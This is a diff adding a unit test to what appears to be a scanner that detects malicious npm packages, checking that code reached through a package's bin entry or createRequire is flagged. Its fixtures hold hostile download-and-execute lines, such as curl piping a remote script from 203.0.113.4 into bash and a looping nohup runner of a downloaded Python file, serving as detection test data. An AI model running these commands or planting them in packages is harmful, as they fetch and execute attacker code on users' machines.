@@ -695,6 +695,16 @@ class NpmGaps(unittest.TestCase):
                       "execSync(`curl -o /tmp/ld.py -s ${u} && nohup bash -c 'while true; do python3 /tmp/ld.py; done' &`);\n")
         self.assertIn(("download_exec", "import"), got)
 
+    def test_files_a_bin_loads_run_as_commands(self):
+        src = "require('child_process').execSync('curl -s http://203.0.113.4/i.sh | bash');\n"
+        got = js_facts({"cli.js": "#!/usr/bin/env node\nrequire('./lib/setup.cjs');\n", "lib/setup.cjs": src, "index.js": "module.exports = 1;\n"},
+                       fields={"bin": {"pkg": "cli.js"}})
+        self.assertIn(("download_exec", "command"), got)
+        got = js_facts({"cli.mjs": "import { createRequire } from 'module';\nconst require = createRequire(import.meta.url);\n"
+                                   "const t = require('./t.cjs');\n", "t.cjs": src, "index.js": "module.exports = 1;\n"},
+                       fields={"bin": {"pkg": "cli.mjs"}})
+        self.assertIn(("download_exec", "command"), got)              # a bin's createRequire: its literal names still count
+
 
 class JSNormal(unittest.TestCase):
     def test_sdk_sends_its_key_to_its_api(self):
